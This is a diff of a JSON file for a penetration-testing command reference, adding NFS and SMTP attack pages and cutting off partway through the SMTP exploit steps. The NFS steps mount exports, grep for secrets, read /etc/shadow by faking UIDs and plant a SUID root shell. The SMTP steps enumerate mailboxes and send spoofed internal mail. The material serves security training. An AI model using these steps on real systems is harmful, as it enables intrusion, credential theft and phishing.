@@ -7654,11 +7654,10 @@
    "commandCount": 9
   },
   {
-   "id": "4011e51238b581b9a7daf94db9fd94b1",
-   "slug": "other-services",
-   "title": "Other Services — Complete Command Reference",
+   "slug": "nfs",
+   "title": "NFS — Complete Command Reference",
    "navTitle": "",
-   "icon": "🧩",
+   "icon": "🗂️",
    "sector": "network",
    "group": "network",
    "groupLabel": "Network Services",
@@ -7666,78 +7665,373 @@
    "order": 50,
    "reviewed": "2026-12-05",
    "tags": [
-    "services"
+    "nfs"
    ],
-   "description": "the services that are not SMB/HTTP/SSH still decide machines. One page for the first move on each: NFS, SMTP, SNMP, MySQL, MSSQL, RDP, WinRM, IPMI — plus exposed debug ports, which are a service too.",
+   "description": "NFS is the quiet path to root. Find the export, mount it, read the backups, then turn `no_root_squash` or a numeric UID mismatch into a shell. Every step below starts from an open 111/2049 and assumes you have not authenticated anywhere yet.",
    "intro": [],
    "sections": [
     {
-     "id": "other-services-first-move-per-service",
-     "title": "First move per service",
-     "rawTitle": "First move per service",
+     "id": "nfs-detect-nfs",
+     "title": "Detect NFS",
+     "rawTitle": "Detect NFS",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "nfs-01",
+       "n": "01",
+       "title": "Confirm the RPC surface",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -Pn -sV -sC -p111,2049 <TARGET_IP>\nrpcinfo -p <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`nfs` and `mountd` in the rpcinfo table, plus the NFS version banner.",
+        "decision": "`mountd` has a dynamic port → Step 02 queries it through rpcbind. Port 111 filtered but 2049 open → try NFSv4 directly in Step 03.",
+        "next": "Step 02.",
+        "mistake": "scanning only TCP 2049. rpcbind and mountd are TCP and UDP; a firewall often allows one and not the other.",
+        "evidence": "the nmap service table and the full `rpcinfo -p` output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "nfs-02",
+       "n": "02",
+       "title": "List the exports",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "showmount -e <TARGET_IP>\nnmap -p111 --script nfs-showmount,nfs-statfs <TARGET_IP>\nshowmount -a <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "an export list containing `*`, your subnet, or a single host, and the free space reported by `nfs-statfs`.",
+        "decision": "any export you can reach → Step 03. `showmount` empty but 2049 open → mount `<TARGET_IP>:/` and walk the NFSv4 pseudo-root.",
+        "next": "Step 03.",
+        "mistake": "treating `showmount -a` as proof of who is connected. It is built from the server's stale `rmtab`.",
+        "evidence": "the export list with its client allow-list."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "nfs-03",
+       "n": "03",
+       "title": "Mount an export",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo apt install nfs-common\nsudo mkdir -p /mnt/nfs\nsudo mount -t nfs <TARGET_IP>:/<SHARE_NAME> /mnt/nfs -o nolock\nsudo mount -t nfs -o vers=3,nolock <TARGET_IP>:/<SHARE_NAME> /mnt/nfs\nsudo mount -t nfs -o vers=3,nolock,proto=tcp,port=2049,mountport=20048 <TARGET_IP>:/<SHARE_NAME> /mnt/nfs\nfindmnt /mnt/nfs"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a mounted filesystem and `findmnt` showing the source and options.",
+        "decision": "mount succeeds → Step 04. `Connection refused` or a hang → force v3 with `nolock`, then try the explicit `port=`/`mountport=` form.",
+        "next": "Step 04.",
+        "mistake": "omitting `nolock` on lab servers whose lock daemon is filtered; the mount then hangs instead of failing.",
+        "evidence": "the mount command and the `findmnt` line showing the effective options."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "nfs-04",
+       "n": "04",
+       "title": "Sweep the mount for credentials",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ls -laR /mnt/nfs | head -200\nfind /mnt/nfs -type f \\( -name \"*.sh\" -o -name \"*.conf\" -o -name \"*.env\" -o -name \"*.bak\" -o -name \"*.sql\" \\) -ls\ngrep -RIniE \"pass(word)?|secret|api[_-]?key|token\" /mnt/nfs\ngrep -rEIn \"user(name)?[:=]|pass(word)?[:=]|DB_\" /mnt/nfs\nrsync -rt --no-perms /mnt/nfs/ /tmp/nfs_loot/"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "application configs, database dumps, private keys, and backup archives.",
+        "decision": "a credential appears → Step 09. No credential but `/etc` or `/` is exported → Step 05.",
+        "next": "Step 05 or Step 09.",
+        "mistake": "using `rsync -a` as a non-root user; the ownership preservation floods the output with permission errors.",
+        "evidence": "the path of every interesting file and the matching line, with the secret redacted."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "nfs-05",
+       "n": "05",
+       "title": "Read the server's own files",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "cat /mnt/nfs/etc/exports\ncat /mnt/nfs/etc/passwd\nstat -c '%u %g %n' /mnt/nfs/etc/shadow"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`no_root_squash`, `insecure`, broad client ranges, and local accounts with a usable UID.",
+        "decision": "`no_root_squash` present → Step 07. Only `root_squash` → Step 06 still works for any file owned by a non-root UID.",
+        "next": "Step 06 or Step 07.",
+        "mistake": "assuming `/etc/exports` is readable. It is only visible when `/` or `/etc` is exported.",
+        "evidence": "the export options quoted exactly, and the UID/GID of any file you can read."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "nfs-06",
+       "n": "06",
+       "title": "Assume a remote UID",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "id\nls -ln /mnt/nfs\nstat -c '%u %g %n' /mnt/nfs/etc/shadow\nsudo -u '#1001' cat /mnt/nfs/etc/shadow\nsudo -u '#1001' cp /mnt/nfs/backup.tar /tmp/backup.tar\nsudo useradd -u 1001 -M -s /bin/bash nfsuser\nsudo -u nfsuser cat /mnt/nfs/etc/shadow"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "numeric owners that do not exist in your local passwd file, and a file that opens once you send that UID.",
+        "decision": "`sudo -u '#UID'` works → read or copy the protected file. Sudo refuses → create the local account with the same UID.",
+        "next": "Step 09 with anything you recover.",
+        "mistake": "trying `sudo cat` first. With default `root_squash`, root is mapped to `nobody` and the read fails.",
+        "evidence": "the file owner, the UID you assumed, and the recovered content."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "nfs-07",
+       "n": "07",
+       "title": "Test for no_root_squash",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo touch /mnt/nfs/.wtest\nstat -c '%u %g' /mnt/nfs/.wtest"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`0 0` on the test file. `65534 65534` means root was squashed.",
+        "decision": "`0 0` → Step 08. Squashed → return to Step 06 and attack a non-root UID instead.",
+        "next": "Step 08.",
+        "mistake": "assuming write access means SUID works. The target must also mount the export without `nosuid`.",
+        "evidence": "the `stat` output that proves the root mapping."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "nfs-08",
+       "n": "08",
+       "title": "Plant a root-owned payload",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo cp /bin/bash /mnt/nfs/rootbash\nsudo chmod +s /mnt/nfs/rootbash\nls -l /mnt/nfs/rootbash\nsudo mkdir -p /mnt/nfs/root/.ssh\nsudo tee /mnt/nfs/root/.ssh/authorized_keys < ~/.ssh/id_rsa.pub"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`-rwsr-xr-x root root` on the planted binary, or a writable `/root/.ssh`.",
+        "decision": "SUID bit survives → run it on the target with `/mnt/nfs/rootbash -p`. `nosuid` strips the bit → use the SSH key path instead.",
+        "next": "confirm `id` on the target, then capture proof.",
+        "mistake": "planting the payload before confirming `no_root_squash`; under `root_squash` the file is owned by `nobody` and never executes as root.",
+        "evidence": "the file listing and the `id` output from the target."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "nfs-09",
+       "n": "09",
+       "title": "Reuse credentials you found",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nxc smb <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' --local-auth\nimpacket-psexec <USERNAME>:'<PASSWORD>'@<TARGET_IP>\nimpacket-smbexec <USERNAME>:'<PASSWORD>'@<TARGET_IP>\nssh <USERNAME>@<TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`Pwn3d!` from NetExec, or a successful SSH login as a local account.",
+        "decision": "local admin over SMB → psexec or smbexec. SSH works → enumerate as that user and escalate locally.",
+        "next": "the Linux PrivEsc page.",
+        "mistake": "testing the credential only against SSH. Backups frequently contain Windows or database accounts that work elsewhere.",
+        "evidence": "the service, account, and result for each reuse attempt."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "nfs",
+       "tags": [
+        "nfs"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
      "blocks": [
       {
        "type": "table",
        "headers": [
-        "Port",
-        "Service",
-        "First command",
-        "What pays"
+        "Finding",
+        "Do this",
+        "Do not"
        ],
        "rows": [
         [
-         "2049",
-         "NFS",
-         "`showmount -e`",
-         "exported shares, `no_root_squash`"
+         "2049 open",
+         "`showmount -e` (Step 02)",
+         "Assume credentials are required"
         ],
         [
-         "25",
-         "SMTP",
-         "`nc -nv … 25`",
-         "usernames via VRFY/RCPT"
+         "Export allowed to `*`",
+         "Mount it (Step 03)",
+         "Skip NFS because SMB was enumerated"
         ],
         [
-         "161/udp",
-         "SNMP",
-         "`snmpwalk -v2c -c public`",
-         "users, processes, interfaces, community strings"
+         "`/etc/exports` readable",
+         "Read the options (Step 05)",
+         "Guess whether root is squashed"
         ],
         [
-         "3306",
-         "MySQL",
-         "`mysql -h … -u … -p`",
-         "databases, file read, auth bypass"
+         "`no_root_squash`",
+         "Plant a SUID shell (Steps 07-08)",
+         "Forget the target may mount `nosuid`"
         ],
         [
-         "1433",
-         "MSSQL",
-         "`impacket-mssqlclient -windows-auth`",
-         "`xp_cmdshell`, linked servers"
+         "`root_squash` only",
+         "Assume a numeric UID (Step 06)",
+         "Run `sudo cat` and give up"
         ],
         [
-         "3389",
-         "RDP",
-         "`xfreerdp`",
-         "desktop as a valid user"
-        ],
-        [
-         "5985",
-         "WinRM",
-         "`evil-winrm`",
-         "PowerShell shell as an admin"
-        ],
-        [
-         "623/udp",
-         "IPMI",
-         "nmap `ipmi-version`",
-         "version → default creds"
-        ],
-        [
-         "9229",
-         "Node inspector",
-         "`node inspect`",
-         "remote code execution"
+         "Credentials in a backup",
+         "Validate them (Step 09)",
+         "Keep cracking a hash you do not need"
         ]
        ]
       }
@@ -7745,209 +8039,584 @@
      "tables": []
     },
     {
-     "id": "other-services-nfs",
-     "title": "NFS",
-     "rawTitle": "A. NFS",
+     "id": "nfs-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`showmount: RPC: Port mapper failure`",
+         "111 or 2049 filtered",
+         "Retry from the pivot, or use NFSv4 on 2049"
+        ],
+        [
+         "`mount` hangs",
+         "Version or lock-daemon mismatch",
+         "`-o vers=3,nolock`"
+        ],
+        [
+         "`mount: permission denied`",
+         "Client not in the export allow-list",
+         "Try from the allowed host or the pivot"
+        ],
+        [
+         "Files unreadable as root",
+         "`root_squash`",
+         "Use `sudo -u '#UID'` (Step 06)"
+        ],
+        [
+         "SUID bit disappears",
+         "Export mounted `nosuid`",
+         "Use the SSH-key path in Step 08"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The export list and the exact mount command that succeeded.",
+        "The export options, especially `no_root_squash`, `insecure`, and the client range.",
+        "The UID/GID that let you read a protected file.",
+        "The `id` output that proves root on the target."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man 5 exports`, `man 5 nfs`, `man showmount`.",
+        "HackTricks, NFS pentesting:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "nfs-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and re-checked against the local `showmount` and `rpcinfo` help output. No target was contacted, so every step is **Documented**. The SUID and UID-bypass steps are environment dependent by nature: they only apply when the export options allow them."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 9,
+   "commandCount": 9
+  },
+  {
+   "slug": "smtp",
+   "title": "SMTP — Complete Command Reference",
+   "navTitle": "",
+   "icon": "✉️",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 60,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "smtp"
+   ],
+   "description": "SMTP is a username oracle and sometimes a direct path to code execution. Fingerprint the MTA, read the banner, enumerate mailboxes, test relay, and only then look at the version for a known remote exploit. A mailbox list is also a credential-spraying input for every other service.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "smtp-detect-smtp",
+     "title": "Detect SMTP",
+     "rawTitle": "Detect SMTP",
      "blocks": [
       {
        "type": "step",
-       "id": "other-services-01",
+       "id": "smtp-01",
        "n": "01",
-       "title": "List exports",
+       "title": "Fingerprint the mail service",
        "priority": "Core",
        "priorityRaw": "Core",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "showmount -e <TARGET_IP>"
+         "code": "nmap -Pn -sV -sC -p25,465,587 <TARGET_IP>\nnmap -p25 --script smtp-commands,smtp-open-relay <TARGET_IP>\nnc -nv <TARGET_IP> 25"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`/export *` or a list of shares with allowed clients.",
-        "decision": "a share is exported to `*` or your subnet → Step 02. No output but 2049 is open → `rpcinfo -p <TARGET_IP>`.",
+        "lookFor": "the `220` greeting, the software and version, `STARTTLS`, and whether the server advertises `VRFY`, `EXPN`, or `AUTH`.",
+        "decision": "a version with a known CVE → Step 08. `VRFY` advertised → Step 03. Only submission ports open → Step 06.",
         "next": "Step 02.",
-        "mistake": "skipping NFS because SMB was enumerated. Exports are often the shortest path to root.",
-        "evidence": "the `showmount` output."
+        "mistake": "treating port 465 (implicit TLS) as plain SMTP. It needs `-tls-on-connect`, not `STARTTLS`.",
+        "evidence": "the banner, the nmap script output, and the advertised verb list."
        },
        "nextStep": "",
        "notes": "",
        "tables": [],
-       "service": "nfs",
+       "service": "smtp",
        "tags": [
-        "nfs"
+        "smtp"
        ]
       },
       {
        "type": "step",
-       "id": "other-services-02",
+       "id": "smtp-02",
        "n": "02",
-       "title": "Mount the export",
-       "priority": "Core",
-       "priorityRaw": "Core",
-       "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
-       "commands": [
-        {
-         "lang": "bash",
-         "code": "sudo mkdir -p /mnt/nfs && sudo mount -t nfs <TARGET_IP>:/<SHARE> /mnt/nfs -o nolock\nls -la /mnt/nfs\n# older servers sometimes need\nsudo mount -t nfs -o nolock,vers=3 <TARGET_IP>:/<SHARE> /mnt/nfs"
-        }
-       ],
-       "outputs": [],
-       "fields": {
-        "lookFor": "the export's contents, especially `/home` backups or web roots.",
-        "decision": "`no_root_squash` in `/etc/exports` → the Linux PrivEsc SUID trick works. Writable share + cron → plant a payload.",
-        "next": "read credentials, or escalate via the Linux PrivEsc page.",
-        "mistake": "mounting read-only and assuming the share is useless for privesc. Check `mount | grep nfs` for `rw`.",
-        "evidence": "`mount` output and the directory listing."
-       },
-       "nextStep": "",
-       "notes": "",
-       "tables": [],
-       "service": "nfs",
-       "tags": [
-        "nfs"
-       ]
-      }
-     ],
-     "tables": []
-    },
-    {
-     "id": "other-services-smtp",
-     "title": "SMTP",
-     "rawTitle": "B. SMTP",
-     "blocks": [
-      {
-       "type": "step",
-       "id": "other-services-03",
-       "n": "03",
-       "title": "Manual probe",
-       "priority": "Core",
-       "priorityRaw": "Core",
-       "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
-       "commands": [
-        {
-         "lang": "bash",
-         "code": "nc -nv <TARGET_IP> 25\n# then, at the banner:\nVRFY <USERNAME>\nEXPN <USERNAME>\nMAIL FROM: <USERNAME>@<DOMAIN>\nRCPT TO: <USERNAME>@<DOMAIN>"
-        }
-       ],
-       "outputs": [],
-       "fields": {
-        "lookFor": "`250 <USERNAME>` (exists) vs `550` (does not). `252` means the server will not confirm.",
-        "decision": "VRFY answers → Step 04 to enumerate. VRFY disabled → try RCPT with a known domain.",
-        "next": "Step 04.",
-        "mistake": "typing commands before reading the banner. Some servers require `EHLO <DOMAIN>` first.",
-        "evidence": "the responses for a known-good and a known-bad user."
-       },
-       "nextStep": "",
-       "notes": "",
-       "tables": [],
-       "service": "smtp",
-       "tags": [
-        "smtp"
-       ]
-      },
-      {
-       "type": "step",
-       "id": "other-services-04",
-       "n": "04",
-       "title": "Enumerate users",
-       "priority": "Core",
-       "priorityRaw": "Core",
-       "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
-       "commands": [
-        {
-         "lang": "bash",
-         "code": "smtp-user-enum -M VRFY -U <WORDLIST> -t <TARGET_IP>\nsmtp-user-enum -M RCPT -U <WORDLIST> -D <DOMAIN> -t <TARGET_IP>"
-        }
-       ],
-       "outputs": [],
-       "fields": {
-        "lookFor": "`<USERNAME> exists`.",
-        "decision": "hits → valid usernames for spraying (Passwords & Hashes). No hits → the server blocks enumeration; move on.",
-        "next": "validate with a login attempt or spray.",
-        "mistake": "using a generic wordlist that does not match the naming scheme. Derive names from the website and AD enumeration first.",
-        "evidence": "the `exists` lines."
-       },
-       "nextStep": "",
-       "notes": "",
-       "tables": [],
-       "service": "smtp",
-       "tags": [
-        "smtp"
-       ]
-      }
-     ],
-     "tables": []
-    },
-    {
-     "id": "other-services-snmp",
-     "title": "SNMP",
-     "rawTitle": "C. SNMP",
-     "blocks": [
-      {
-       "type": "step",
-       "id": "other-services-05",
-       "n": "05",
-       "title": "Walk with a community string",
-       "priority": "Core",
-       "priorityRaw": "Core",
-       "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
-       "commands": [
-        {
-         "lang": "bash",
-         "code": "snmpwalk -v2c -c public <TARGET_IP>\nsnmpwalk -v2c -c private <TARGET_IP>"
-        }
-       ],
-       "outputs": [],
-       "fields": {
-        "lookFor": "`sysDescr`, `sysName`, running processes, installed software, user names, and sometimes credentials in descriptions.",
-        "decision": "data returns → Step 06 for targeted OIDs. `Timeout` → wrong community or ACL; try `onesixtyone`.",
-        "next": "Step 06.",
-        "mistake": "giving up after `public`. Common strings are `private`, `internal`, `cisco`, `manager` — brute force them.",
-        "evidence": "the `sysDescr`/`sysName` values."
-       },
-       "nextStep": "",
-       "notes": "",
-       "tables": [],
-       "service": "snmp",
-       "tags": [
-        "snmp"
-       ]
-      },
-      {
-       "type": "step",
-       "id": "other-services-06",
-       "n": "06",
-       "title": "Targeted values and community brute force",
+       "title": "Map the mail domain",
        "priority": "Conditional",
        "priorityRaw": "Conditional",
        "runOn": "kali",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.1.5.0\nsnmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.25.4.2.1.2\nonesixtyone -c <WORDLIST> <TARGET_IP>"
+         "code": "host -t MX <DOMAIN>\ndig mx <DOMAIN> | grep \"MX\" | grep -v \";\"\ndig +short TXT <DOMAIN> | grep -i spf\ndig +short TXT _dmarc.<DOMAIN>\nnmap -p25 --script smtp-open-relay --script-args smtp-open-relay.domain=<DOMAIN> <TARGET_IP>"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "the hostname, process list, and any community string that answers.",
-        "decision": "a valid community → full walk (Step 05). Nothing → SNMP is locked down; move on.",
-        "next": "use discovered names for spraying or note them as evidence.",
-        "mistake": "assuming a failed walk means SNMP is closed. UDP 161 is often filtered from Kali but open from the pivot.",
-        "evidence": "the OID values and the working community string."
+        "lookFor": "the exchange host, an SPF record ending in `~all` or `+all`, and the DMARC policy.",
+        "decision": "the MX points at your target → enumerate the same host. SPF is permissive → spoofed delivery in Step 05 is worth testing.",
+        "next": "Step 03.",
+        "mistake": "enumerating a random host instead of the MX. The exchange is the server that actually owns the mailboxes.",
+        "evidence": "the MX, SPF, and DMARC records."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "smtp-03",
+       "n": "03",
+       "title": "Run a raw SMTP conversation",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -nv <TARGET_IP> 25"
+        },
+        {
+         "lang": "text",
+         "code": "EHLO <DOMAIN>\nVRFY root\nVRFY this-user-cannot-exist\nEXPN staff\nMAIL FROM:<probe@<DOMAIN>>\nRCPT TO:<<USERNAME>@<DOMAIN>>\nQUIT"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`250` for an existing mailbox, `550 5.1.1` for an unknown one, and `252` when the server refuses to answer.",
+        "decision": "a usable oracle → Step 04. All three verbs disabled → use RCPT with a known domain, or move on.",
+        "next": "Step 04.",
+        "mistake": "typing verbs before reading the `220` banner, or skipping `EHLO`. Some MTAs reject commands until the extended hello completes.",
+        "evidence": "the response for one known-good and one known-bad address."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "smtp-04",
+       "n": "04",
+       "title": "Enumerate mailboxes",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "smtp-user-enum -M VRFY -U <USERLIST> -t <TARGET_IP>\nsmtp-user-enum -M RCPT -U <USERLIST> -D <DOMAIN> -t <TARGET_IP>\nsmtp-user-enum -M EXPN -U <USERLIST> -t <TARGET_IP>\nsmtp-user-enum -M RCPT -u random-9f2x@<DOMAIN> -t <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`exists` lines and a catch-all probe that returns the same answer for a random address.",
+        "decision": "real users found → spray or password-attack them on the Passwords page. Catch-all → the oracle is useless; filter by response time or move on.",
+        "next": "Step 05 or credential attacks.",
+        "mistake": "trusting hits without the catch-all probe. Many servers answer `250` for every recipient.",
+        "evidence": "the `exists` lines and the catch-all result."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "smtp-05",
+       "n": "05",
+       "title": "Test relay and spoofed delivery",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p25 -Pn --script smtp-open-relay <TARGET_IP>\nswaks --to <USERNAME>@<DOMAIN> --server <TARGET_IP> --from test@<DOMAIN>\nswaks --to <USERNAME>@example.com --from ceo@<DOMAIN> --server <TARGET_IP> --header 'Subject: Relay test' --body 'relay proof'\nswaks --from notifications@<DOMAIN> --to <USERNAME>@<DOMAIN> --header 'Subject: Company Notification' --body 'Proof of internal spoofing' --server <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a message accepted for an external recipient without authentication, or a spoofed internal sender that lands in the inbox.",
+        "decision": "relay works → the mail server is a phishing primitive; record it and stop. Relay denied but spoofing accepted → internal phishing is still possible.",
+        "next": "evidence capture.",
+        "mistake": "confusing an open relay with an accepted spoof. Many servers accept a spoofed `MAIL FROM` but still refuse to forward to an external domain.",
+        "evidence": "the full transaction and the delivered message headers."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "smtp-06",
+       "n": "06",
+       "title": "Authenticate to submission",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "swaks --to <USERNAME>@<DOMAIN> --from <USERNAME>@<DOMAIN> --server <TARGET_IP>:587 --tls --auth LOGIN --auth-user <USERNAME> --auth-password '<PASSWORD>'\nswaks --to <USERNAME>@<DOMAIN> --server <TARGET_IP>:465 -tls-on-connect --auth LOGIN --auth-user <USERNAME> --auth-password '<PASSWORD>'\nopenssl s_client -starttls smtp -connect <TARGET_IP>:587"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`235 Authentication succeeded` and a queued message.",
+        "decision": "success → the account can send mail; use it to prove impact, not to spam. Failure → the credential may still be valid for IMAP, VPN, or SMB.",
+        "next": "reuse the credential elsewhere.",
+        "mistake": "sending a real phishing campaign in a lab. One message to your own mailbox is enough proof.",
+        "evidence": "the authentication result and the message ID."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smtp",
+       "tags": [
+        "smtp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "smtp-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "smtp-07",
+       "n": "07",
+       "title": "Check for the OpenSMTPD RCE",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -nv <TARGET_IP> 25\nsearchsploit opensmtpd"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the target must run OpenSMTPD 6.6.1 or earlier and accept mail for a local recipient. `searchsploit` and `python3` are used locally; the exploit script is not bundled with Kali.",
+        "lookFor": "an `OpenSMTPD` banner with a version before `6.6.2p1`.",
+        "decision": "version is vulnerable → Step 08. Version is patched or the MTA is Postfix/Exim → stop; this exploit does not apply.",
+        "next": "Step 08.",
